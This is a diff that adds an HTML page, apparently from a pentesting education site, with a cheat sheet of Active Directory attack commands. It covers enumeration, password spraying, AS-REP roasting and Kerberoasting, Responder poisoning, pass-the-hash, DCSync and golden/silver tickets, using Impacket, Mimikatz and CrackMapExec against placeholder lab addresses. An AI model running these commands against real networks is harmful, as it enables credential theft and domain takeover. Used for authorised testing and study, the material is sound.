@@ -1,0 +1,771 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Active Directory Attacks Guide - EthicalHackHub</title>
+    <link rel="stylesheet" href="styles.css">
+    <style>
+        .ad-hero {
+            background: linear-gradient(135deg, #0a0a0a 0%, #1a1a2e 30%, #2e0a2e 70%, #1a1a2e 100%);
+            padding: 4rem 2rem;
+            text-align: center;
+            border-bottom: 1px solid #333;
+        }
+
+        .ad-hero h1 {
+            font-size: 3rem;
+            background: linear-gradient(135deg, #0078d4, #00bcf2, #a855f7);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+            margin-bottom: 0.75rem;
+        }
+
+        .ad-container {
+            max-width: 1100px;
+            margin: 0 auto;
+            padding: 2rem;
+        }
+
+        .phase-nav {
+            display: flex;
+            flex-wrap: wrap;
+            justify-content: center;
+            gap: 0.75rem;
+            margin-bottom: 2rem;
+        }
+
+        .phase-nav a {
+            padding: 0.625rem 1.25rem;
+            background: rgba(0, 120, 212, 0.1);
+            border: 1px solid rgba(0, 120, 212, 0.3);
+            border-radius: 20px;
+            color: #0078d4;
+            text-decoration: none;
+            font-size: 0.9rem;
+            transition: all 0.2s;
+        }
+
+        .phase-nav a:hover {
+            background: rgba(0, 120, 212, 0.2);
+            transform: translateY(-2px);
+        }
+
+        .section {
+            background: linear-gradient(145deg, #1a1a2e, #16213e);
+            border: 1px solid #333;
+            border-radius: 16px;
+            margin-bottom: 1.5rem;
+            overflow: hidden;
+        }
+
+        .section-header {
+            background: rgba(0, 120, 212, 0.1);
+            padding: 1rem 1.5rem;
+            cursor: pointer;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .section-header:hover {
+            background: rgba(0, 120, 212, 0.15);
+        }
+
+        .section-title {
+            color: #00bcf2;
+            font-size: 1.1rem;
+            font-weight: 600;
+            display: flex;
+            align-items: center;
+            gap: 0.75rem;
+        }
+
+        .phase-badge {
+            background: rgba(168, 85, 247, 0.2);
+            color: #a855f7;
+            padding: 0.25rem 0.75rem;
+            border-radius: 20px;
+            font-size: 0.75rem;
+        }
+
+        .toggle-icon {
+            color: #666;
+            transition: transform 0.3s;
+        }
+
+        .section.open .toggle-icon {
+            transform: rotate(180deg);
+        }
+
+        .section-content {
+            max-height: 0;
+            overflow: hidden;
+            transition: max-height 0.3s ease;
+        }
+
+        .section.open .section-content {
+            max-height: 8000px;
+        }
+
+        .section-body {
+            padding: 1.5rem;
+        }
+
+        .attack-card {
+            background: #0d1117;
+            border: 1px solid #333;
+            border-radius: 12px;
+            margin-bottom: 1rem;
+            overflow: hidden;
+        }
+
+        .attack-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 1rem;
+            background: rgba(255, 71, 87, 0.1);
+            border-bottom: 1px solid #333;
+        }
+
+        .attack-name {
+            color: #ff6b6b;
+            font-weight: 600;
+        }
+
+        .severity-tag {
+            padding: 0.25rem 0.625rem;
+            border-radius: 4px;
+            font-size: 0.7rem;
+            font-weight: 600;
+        }
+
+        .severity-tag.critical {
+            background: rgba(255, 71, 87, 0.2);
+            color: #ff4757;
+        }
+
+        .severity-tag.high {
+            background: rgba(255, 152, 0, 0.2);
+            color: #ff9800;
+        }
+
+        .severity-tag.medium {
+            background: rgba(254, 202, 87, 0.2);
+            color: #feca57;
+        }
+
+        .attack-body {
+            padding: 1rem;
+        }
+
+        .attack-desc {
+            color: #aaa;
+            font-size: 0.9rem;
+            margin-bottom: 1rem;
+        }
+
+        .cmd-block {
+            background: rgba(0, 0, 0, 0.3);
+            border-radius: 8px;
+            margin-bottom: 0.75rem;
+            overflow: hidden;
+        }
+
+        .cmd-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 0.625rem 1rem;
+            background: rgba(0, 0, 0, 0.3);
+            border-bottom: 1px solid #333;
+        }
+
+        .cmd-tool {
+            color: #00e5ff;
+            font-size: 0.8rem;
+            font-weight: 600;
+        }
+
+        .copy-btn {
+            background: rgba(0, 255, 135, 0.2);
+            border: none;
+            border-radius: 4px;
+            color: #00ff87;
+            padding: 0.25rem 0.625rem;
+            cursor: pointer;
+            font-size: 0.7rem;
+        }
+
+        .cmd-code {
+            padding: 0.75rem 1rem;
+            font-family: 'Consolas', 'Monaco', monospace;
+            font-size: 0.8rem;
+            color: #00ff87;
+            overflow-x: auto;
+            white-space: pre-wrap;
+        }
+
+        .prereq-box {
+            background: rgba(254, 202, 87, 0.1);
+            border: 1px solid rgba(254, 202, 87, 0.3);
+            border-radius: 8px;
+            padding: 0.75rem 1rem;
+            margin-bottom: 0.75rem;
+        }
+
+        .prereq-box h5 {
+            color: #feca57;
+            margin: 0 0 0.375rem;
+            font-size: 0.8rem;
+        }
+
+        .prereq-box p {
+            color: #aaa;
+            margin: 0;
+            font-size: 0.8rem;
+        }
+
+        .tool-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(250px, 1fr));
+            gap: 1rem;
+            margin-top: 1rem;
+        }
+
+        .tool-card {
+            background: #0d1117;
+            border: 1px solid #333;
+            border-radius: 8px;
+            padding: 1rem;
+        }
+
+        .tool-card h4 {
+            color: #00e5ff;
+            margin: 0 0 0.5rem;
+        }
+
+        .tool-card p {
+            color: #888;
+            margin: 0;
+            font-size: 0.85rem;
+        }
+
+        .tool-tag {
+            display: inline-block;
+            background: rgba(168, 85, 247, 0.2);
+            color: #a855f7;
+            padding: 0.125rem 0.5rem;
+            border-radius: 4px;
+            font-size: 0.7rem;
+            margin-top: 0.5rem;
+        }
+
+        .tip-box {
+            background: rgba(0, 255, 135, 0.1);
+            border: 1px solid rgba(0, 255, 135, 0.3);
+            border-radius: 8px;
+            padding: 1rem;
+            margin-top: 1rem;
+        }
+
+        .tip-box h4 {
+            color: #00ff87;
+            margin: 0 0 0.5rem;
+        }
+
+        .tip-box p {
+            color: #aaa;
+            margin: 0;
+            font-size: 0.85rem;
+        }
+
+        @media (max-width: 768px) {
+            .ad-hero h1 {
+                font-size: 2rem;
+            }
+        }
+    </style>
+</head>
+
+<body>
+    <header class="header">
+        <nav class="nav-container">
+            <a href="index.html" class="logo">🔥 EthicalHackHub</a>
+            <div class="nav-links">
+                <a href="index.html">Home</a>
+                <a href="dashboard.html">Dashboard</a>
+                <a href="ad-attacks.html" class="active">AD Attacks</a>
+                <a href="login.html" class="btn-login">Login</a>
+            </div>
+        </nav>
+    </header>
+
+    <section class="ad-hero">
+        <h1>🏢 Active Directory Attacks</h1>
+        <p style="color: #aaa; max-width: 600px; margin: 0 auto;">Complete guide to AD pentesting - from enumeration to
+            domain admin.</p>
+    </section>
+
+    <div class="ad-container">
+        <!-- Phase Navigation -->
+        <div class="phase-nav">
+            <a href="#enum">🔍 Enumeration</a>
+            <a href="#initial">🚪 Initial Access</a>
+            <a href="#execution">⚡ Execution</a>
+            <a href="#lateral">↔️ Lateral Movement</a>
+            <a href="#persistence">🔒 Persistence</a>
+            <a href="#privesc">👑 Domain Admin</a>
+        </div>
+
+        <!-- Enumeration -->
+        <div class="section open" id="enum" onclick="toggleSection(this)">
+            <div class="section-header">
+                <span class="section-title">🔍 Enumeration</span>
+                <span class="phase-badge">Phase 1</span>
+                <span class="toggle-icon">▼</span>
+            </div>
+            <div class="section-content">
+                <div class="section-body">
+                    <div class="attack-card">
+                        <div class="attack-header">
+                            <span class="attack-name">Domain Enumeration (No Creds)</span>
+                            <span class="severity-tag medium">Recon</span>
+                        </div>
+                        <div class="attack-body">
+                            <p class="attack-desc">Basic domain information gathering without credentials.</p>
+                            <div class="cmd-block">
+                                <div class="cmd-header">
+                                    <span class="cmd-tool">nmap</span>
+                                    <button class="copy-btn" onclick="copyCmd(this, event)">📋</button>
+                                </div>
+                                <div class="cmd-code">nmap -p 389,636,88,445 -sV 10.10.10.0/24</div>
+                            </div>
+                            <div class="cmd-block">
+                                <div class="cmd-header">
+                                    <span class="cmd-tool">enum4linux</span>
+                                    <button class="copy-btn" onclick="copyCmd(this, event)">📋</button>
+                                </div>
+                                <div class="cmd-code">enum4linux -a 10.10.10.1</div>
+                            </div>
+                            <div class="cmd-block">
+                                <div class="cmd-header">
+                                    <span class="cmd-tool">SMB Null Session</span>
+                                    <button class="copy-btn" onclick="copyCmd(this, event)">📋</button>
+                                </div>
+                                <div class="cmd-code">smbclient -L //10.10.10.1 -N
+                                    crackmapexec smb 10.10.10.1 -u '' -p ''</div>
+                            </div>
+                        </div>
+                    </div>
+
+                    <div class="attack-card">
+                        <div class="attack-header">
+                            <span class="attack-name">User Enumeration</span>
+                            <span class="severity-tag medium">Recon</span>
+                        </div>
+                        <div class="attack-body">
+                            <p class="attack-desc">Find valid usernames in the domain.</p>
+                            <div class="cmd-block">
+                                <div class="cmd-header">
+                                    <span class="cmd-tool">Kerbrute</span>
+                                    <button class="copy-btn" onclick="copyCmd(this, event)">📋</button>
+                                </div>
+                                <div class="cmd-code">kerbrute userenum -d domain.local --dc 10.10.10.1 users.txt</div>
+                            </div>
+                            <div class="cmd-block">
+                                <div class="cmd-header">
+                                    <span class="cmd-tool">GetADUsers (Impacket)</span>
+                                    <button class="copy-btn" onclick="copyCmd(this, event)">📋</button>
+                                </div>
+                                <div class="cmd-code">GetADUsers.py -all -dc-ip 10.10.10.1 domain.local/user:password
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+
+                    <div class="attack-card">
+                        <div class="attack-header">
+                            <span class="attack-name">BloodHound Collection</span>
+                            <span class="severity-tag high">Essential</span>
+                        </div>
+                        <div class="attack-body">
+                            <p class="attack-desc">Collect AD data for attack path analysis.</p>
+                            <div class="cmd-block">
+                                <div class="cmd-header">
+                                    <span class="cmd-tool">SharpHound (Windows)</span>
+                                    <button class="copy-btn" onclick="copyCmd(this, event)">📋</button>
+                                </div>
+                                <div class="cmd-code">.\SharpHound.exe -c All --zipfilename output.zip</div>
+                            </div>
+                            <div class="cmd-block">
+                                <div class="cmd-header">
+                                    <span class="cmd-tool">bloodhound-python (Linux)</span>
+                                    <button class="copy-btn" onclick="copyCmd(this, event)">📋</button>
+                                </div>
+                                <div class="cmd-code">bloodhound-python -u user -p 'password' -d domain.local -dc
+                                    dc01.domain.local -c All</div>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- Initial Access -->
+        <div class="section" id="initial" onclick="toggleSection(this)">
+            <div class="section-header">
+                <span class="section-title">🚪 Initial Access</span>
+                <span class="phase-badge">Phase 2</span>
+                <span class="toggle-icon">▼</span>
+            </div>
+            <div class="section-content">
+                <div class="section-body">
+                    <div class="attack-card">
+                        <div class="attack-header">
+                            <span class="attack-name">AS-REP Roasting</span>
+                            <span class="severity-tag high">High</span>
+                        </div>
+                        <div class="attack-body">
+                            <p class="attack-desc">Get hashes for accounts with "Do not require Kerberos
+                                preauthentication".</p>
+                            <div class="prereq-box">
+                                <h5>Prerequisites</h5>
+                                <p>Valid username list, accounts with DONT_REQ_PREAUTH flag</p>
+                            </div>
+                            <div class="cmd-block">
+                                <div class="cmd-header">
+                                    <span class="cmd-tool">GetNPUsers (Impacket)</span>
+                                    <button class="copy-btn" onclick="copyCmd(this, event)">📋</button>
+                                </div>
+                                <div class="cmd-code">GetNPUsers.py domain.local/ -usersfile users.txt -format hashcat
+                                    -outputfile hashes.txt -dc-ip 10.10.10.1</div>
+                            </div>
+                            <div class="cmd-block">
+                                <div class="cmd-header">
+                                    <span class="cmd-tool">Crack with Hashcat</span>
+                                    <button class="copy-btn" onclick="copyCmd(this, event)">📋</button>
+                                </div>
+                                <div class="cmd-code">hashcat -m 18200 hashes.txt rockyou.txt</div>
+                            </div>
+                        </div>
+                    </div>
+
+                    <div class="attack-card">
+                        <div class="attack-header">
+                            <span class="attack-name">Password Spraying</span>
+                            <span class="severity-tag high">High</span>
+                        </div>
+                        <div class="attack-body">
+                            <p class="attack-desc">Try common passwords against multiple accounts.</p>
+                            <div class="prereq-box">
+                                <h5>Warning</h5>
+                                <p>Be careful of lockout policies! Check: net accounts /domain</p>
+                            </div>
+                            <div class="cmd-block">
+                                <div class="cmd-header">
+                                    <span class="cmd-tool">Kerbrute</span>
+                                    <button class="copy-btn" onclick="copyCmd(this, event)">📋</button>
+                                </div>
+                                <div class="cmd-code">kerbrute passwordspray -d domain.local --dc 10.10.10.1 users.txt
+                                    'Password123!'</div>
+                            </div>
+                            <div class="cmd-block">
+                                <div class="cmd-header">
+                                    <span class="cmd-tool">CrackMapExec</span>
+                                    <button class="copy-btn" onclick="copyCmd(this, event)">📋</button>
+                                </div>
+                                <div class="cmd-code">crackmapexec smb 10.10.10.1 -u users.txt -p 'Password123!'
+                                    --continue-on-success</div>
+                            </div>
+                        </div>
+                    </div>
+
+                    <div class="attack-card">
+                        <div class="attack-header">
+                            <span class="attack-name">LLMNR/NBT-NS Poisoning</span>
+                            <span class="severity-tag critical">Critical</span>
+                        </div>
+                        <div class="attack-body">
+                            <p class="attack-desc">Capture NTLMv2 hashes by poisoning local name resolution.</p>
+                            <div class="cmd-block">
+                                <div class="cmd-header">
+                                    <span class="cmd-tool">Responder</span>
+                                    <button class="copy-btn" onclick="copyCmd(this, event)">📋</button>
+                                </div>
+                                <div class="cmd-code">responder -I eth0 -wv</div>
+                            </div>
+                            <div class="cmd-block">
+                                <div class="cmd-header">
+                                    <span class="cmd-tool">Crack NTLMv2</span>
+                                    <button class="copy-btn" onclick="copyCmd(this, event)">📋</button>
+                                </div>
+                                <div class="cmd-code">hashcat -m 5600 hashes.txt rockyou.txt</div>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- Lateral Movement -->
+        <div class="section" id="lateral" onclick="toggleSection(this)">
+            <div class="section-header">
+                <span class="section-title">↔️ Lateral Movement</span>
+                <span class="phase-badge">Phase 3</span>
+                <span class="toggle-icon">▼</span>
+            </div>
+            <div class="section-content">
+                <div class="section-body">
+                    <div class="attack-card">
+                        <div class="attack-header">
+                            <span class="attack-name">Pass the Hash (PtH)</span>
+                            <span class="severity-tag critical">Critical</span>
+                        </div>
+                        <div class="attack-body">
+                            <p class="attack-desc">Use NTLM hash to authenticate without cracking.</p>
+                            <div class="cmd-block">
+                                <div class="cmd-header">
+                                    <span class="cmd-tool">CrackMapExec</span>
+                                    <button class="copy-btn" onclick="copyCmd(this, event)">📋</button>
+                                </div>
+                                <div class="cmd-code">crackmapexec smb 10.10.10.0/24 -u administrator -H
+                                    'aad3b435b51404eeaad3b435b51404ee:hash'</div>
+                            </div>
+                            <div class="cmd-block">
+                                <div class="cmd-header">
+                                    <span class="cmd-tool">psexec (Impacket)</span>
+                                    <button class="copy-btn" onclick="copyCmd(this, event)">📋</button>
+                                </div>
+                                <div class="cmd-code">psexec.py -hashes :NTLM_HASH domain.local/administrator@10.10.10.1
+                                </div>
+                            </div>
+                            <div class="cmd-block">
+                                <div class="cmd-header">
+                                    <span class="cmd-tool">evil-winrm</span>
+                                    <button class="copy-btn" onclick="copyCmd(this, event)">📋</button>
+                                </div>
+                                <div class="cmd-code">evil-winrm -i 10.10.10.1 -u administrator -H NTLM_HASH</div>
+                            </div>
+                        </div>
+                    </div>
+
+                    <div class="attack-card">
+                        <div class="attack-header">
+                            <span class="attack-name">Pass the Ticket (PtT)</span>
+                            <span class="severity-tag critical">Critical</span>
+                        </div>
+                        <div class="attack-body">
+                            <p class="attack-desc">Use Kerberos tickets to authenticate.</p>
+                            <div class="cmd-block">
+                                <div class="cmd-header">
+                                    <span class="cmd-tool">Export Ticket (Mimikatz)</span>
+                                    <button class="copy-btn" onclick="copyCmd(this, event)">📋</button>
+                                </div>
+                                <div class="cmd-code">sekurlsa::tickets /export</div>
+                            </div>
+                            <div class="cmd-block">
+                                <div class="cmd-header">
+                                    <span class="cmd-tool">Import Ticket (Linux)</span>
+                                    <button class="copy-btn" onclick="copyCmd(this, event)">📋</button>
+                                </div>
+                                <div class="cmd-code">export KRB5CCNAME=/path/to/ticket.ccache
+                                    psexec.py -k -no-pass domain.local/user@target</div>
+                            </div>
+                        </div>
+                    </div>
+
+                    <div class="attack-card">
+                        <div class="attack-header">
+                            <span class="attack-name">Kerberoasting</span>
+                            <span class="severity-tag high">High</span>
+                        </div>
+                        <div class="attack-body">
+                            <p class="attack-desc">Request TGS tickets for service accounts and crack offline.</p>
+                            <div class="cmd-block">
+                                <div class="cmd-header">
+                                    <span class="cmd-tool">GetUserSPNs (Impacket)</span>
+                                    <button class="copy-btn" onclick="copyCmd(this, event)">📋</button>
+                                </div>
+                                <div class="cmd-code">GetUserSPNs.py domain.local/user:password -dc-ip 10.10.10.1
+                                    -request -outputfile kerberoast.txt</div>
+                            </div>
+                            <div class="cmd-block">
+                                <div class="cmd-header">
+                                    <span class="cmd-tool">Crack TGS</span>
+                                    <button class="copy-btn" onclick="copyCmd(this, event)">📋</button>
+                                </div>
+                                <div class="cmd-code">hashcat -m 13100 kerberoast.txt rockyou.txt</div>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- Domain Admin -->
+        <div class="section" id="privesc" onclick="toggleSection(this)">
+            <div class="section-header">
+                <span class="section-title">👑 Domain Admin Attacks</span>
+                <span class="phase-badge">Phase 4</span>
+                <span class="toggle-icon">▼</span>
+            </div>
+            <div class="section-content">
+                <div class="section-body">
+                    <div class="attack-card">
+                        <div class="attack-header">
+                            <span class="attack-name">DCSync Attack</span>
+                            <span class="severity-tag critical">Critical</span>
+                        </div>
+                        <div class="attack-body">
+                            <p class="attack-desc">Replicate DC to get all password hashes (requires Replicating
+                                Directory Changes rights).</p>
+                            <div class="cmd-block">
+                                <div class="cmd-header">
+                                    <span class="cmd-tool">secretsdump (Impacket)</span>
+                                    <button class="copy-btn" onclick="copyCmd(this, event)">📋</button>
+                                </div>
+                                <div class="cmd-code">secretsdump.py domain.local/admin:password@10.10.10.1</div>
+                            </div>
+                            <div class="cmd-block">
+                                <div class="cmd-header">
+                                    <span class="cmd-tool">Mimikatz</span>
+                                    <button class="copy-btn" onclick="copyCmd(this, event)">📋</button>
+                                </div>
+                                <div class="cmd-code">lsadump::dcsync /domain:domain.local /user:krbtgt</div>
+                            </div>
+                        </div>
+                    </div>
+
+                    <div class="attack-card">
+                        <div class="attack-header">
+                            <span class="attack-name">Golden Ticket</span>
+                            <span class="severity-tag critical">Critical</span>
+                        </div>
+                        <div class="attack-body">
+                            <p class="attack-desc">Create a forged TGT for any user using krbtgt hash.</p>
+                            <div class="prereq-box">
+                                <h5>Prerequisites</h5>
+                                <p>krbtgt hash, Domain SID</p>
+                            </div>
+                            <div class="cmd-block">
+                                <div class="cmd-header">
+                                    <span class="cmd-tool">Mimikatz</span>
+                                    <button class="copy-btn" onclick="copyCmd(this, event)">📋</button>
+                                </div>
+                                <div class="cmd-code">kerberos::golden /user:Administrator /domain:domain.local
+                                    /sid:S-1-5-21-... /krbtgt:HASH /ptt</div>
+                            </div>
+                            <div class="cmd-block">
+                                <div class="cmd-header">
+                                    <span class="cmd-tool">ticketer (Impacket)</span>
+                                    <button class="copy-btn" onclick="copyCmd(this, event)">📋</button>
+                                </div>
+                                <div class="cmd-code">ticketer.py -nthash KRBTGT_HASH -domain-sid S-1-5-21-... -domain
+                                    domain.local Administrator</div>
+                            </div>
+                        </div>
+                    </div>
+
+                    <div class="attack-card">
+                        <div class="attack-header">
+                            <span class="attack-name">Silver Ticket</span>
+                            <span class="severity-tag high">High</span>
+                        </div>
+                        <div class="attack-body">
+                            <p class="attack-desc">Create forged TGS for specific service using service account hash.
+                            </p>
+                            <div class="cmd-block">
+                                <div class="cmd-header">
+                                    <span class="cmd-tool">Mimikatz</span>
+                                    <button class="copy-btn" onclick="copyCmd(this, event)">📋</button>
+                                </div>
+                                <div class="cmd-code">kerberos::golden /user:Administrator /domain:domain.local
+                                    /sid:S-1-5-21-... /target:server.domain.local /service:cifs /rc4:HASH /ptt</div>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- Tools Section -->
+        <div class="section" onclick="toggleSection(this)">
+            <div class="section-header">
+                <span class="section-title">🛠️ Essential AD Tools</span>
+                <span class="toggle-icon">▼</span>
+            </div>
+            <div class="section-content">
+                <div class="section-body">
+                    <div class="tool-grid">
+                        <div class="tool-card">
+                            <h4>Impacket</h4>
+                            <p>Python collection for network protocols</p>
+                            <span class="tool-tag">Essential</span>
+                        </div>
+                        <div class="tool-card">
+                            <h4>Mimikatz</h4>
+                            <p>Credential extraction and manipulation</p>
+                            <span class="tool-tag">Windows</span>
+                        </div>
+                        <div class="tool-card">
+                            <h4>BloodHound</h4>
+                            <p>AD attack path visualization</p>
+                            <span class="tool-tag">Analysis</span>
+                        </div>
+                        <div class="tool-card">
+                            <h4>CrackMapExec</h4>
+                            <p>Swiss army knife for AD</p>
+                            <span class="tool-tag">Essential</span>
+                        </div>
+                        <div class="tool-card">
+                            <h4>Rubeus</h4>
+                            <p>Kerberos manipulation and attacks</p>
+                            <span class="tool-tag">Windows</span>
+                        </div>
+                        <div class="tool-card">
+                            <h4>Evil-WinRM</h4>
+                            <p>WinRM shell with extra features</p>
+                            <span class="tool-tag">Access</span>
+                        </div>
+                        <div class="tool-card">
+                            <h4>Kerbrute</h4>
+                            <p>Kerberos user enumeration</p>
+                            <span class="tool-tag">Enum</span>
+                        </div>
+                        <div class="tool-card">
+                            <h4>Responder</h4>
+                            <p>LLMNR/NBT-NS poisoning</p>
+                            <span class="tool-tag">MitM</span>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <footer
+        style="background: #0d1117; padding: 2rem; text-align: center; border-top: 1px solid #333; margin-top: 2rem;">
+        <p style="color: #666;">© 2026 EthicalHackHub. Pwn Responsibly! 🏢</p>
+    </footer>
+
+    <script>
+        function toggleSection(section) {
+            if (event.target.tagName === 'A' || event.target.classList.contains('copy-btn')) return;
+            section.classList.toggle('open');
+        }
+
+        function copyCmd(btn, e) {
+            e.stopPropagation();
+            const code = btn.closest('.cmd-block').querySelector('.cmd-code').textContent;
+            navigator.clipboard.writeText(code);
+            btn.textContent = '✅';
+            setTimeout(() => { btn.textContent = '📋'; }, 2000);
+        }
+    </script>
+</body>
+
+</html>
